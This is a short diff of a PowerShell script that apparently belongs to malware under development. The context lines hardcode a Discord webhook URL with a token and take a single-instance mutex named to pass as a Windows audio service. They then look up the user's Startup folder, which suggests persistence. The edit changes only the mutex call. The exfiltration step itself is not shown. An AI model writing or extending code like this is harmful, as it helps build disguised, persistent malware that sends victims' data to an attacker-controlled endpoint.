@@ -1,7 +1,7 @@
 $webhook = "https://discord.com/api/webhooks/1579877446818336899/Hbc-B_j9_pV-T_-zsKOEUvRnUKxX1QJo0CsVuv3Pq0CtxSsP872_dxjCPXkZNxeJw0Oq"
 
 $guardName = "Local\SysAudioHostGuard_4912"
-$guard = New-Object System.Threading.Mutex($false, $guardName, [ref]$isNew)
+$guard = New-Object System.Threading.Mutex($false, $guardName)
 if (-not $guard.WaitOne(0)) { exit }
 
 $startupDir = [Environment]::GetFolderPath('Startup')
